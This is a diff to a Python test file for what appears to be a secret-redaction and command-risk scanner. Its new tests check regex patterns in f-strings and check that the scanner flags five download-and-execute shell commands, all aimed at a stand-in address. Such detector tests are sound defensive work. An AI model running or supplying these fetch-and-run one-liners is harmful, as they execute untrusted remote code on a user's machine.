@@ -176,3 +176,16 @@ def test_many_passwords_are_all_blanked_quickly():
     t = time.time()
     r = look("a.sh", "\n".join(f"PASSWORD{i}=value-number-{i}-x" for i in range(6000)) + "\nDB_PASSWORD_PROD=final-value-here\n")[2]
     assert r["private"]["Password in a setting"] >= 400 and "value-number" not in json.dumps(r) and "final-value" not in json.dumps(r) and time.time() - t < 15
+
+
+def test_no_pattern_has_its_counts_swallowed():
+    """In an f-string a bare {1,9} turns into the text (1, 9) and the pattern quietly stops matching."""
+    import ast
+    for f in HERE.parent.glob("*.py"):
+        for n in ast.walk(ast.parse(f.read_text(encoding="utf-8"))):
+            assert not (isinstance(n, ast.FormattedValue) and isinstance(n.value, (ast.Tuple, ast.Constant))), f"{f.name}:{n.lineno}"
+
+
+@pytest.mark.parametrize("cmd", ["bash -c \"$(curl -fsSL http://203.0.113.9/a)\"", "sh <(curl http://203.0.113.9/a)", "python -c \"$(wget -qO- http://203.0.113.9/a)\"", "curl http://203.0.113.9/a -o /x && chmod +x /x", "sudo bash -c `curl http://203.0.113.9/a`"])
+def test_every_way_to_download_and_run_is_known(cmd):
+    assert "download" in setups.risk(cmd), cmd
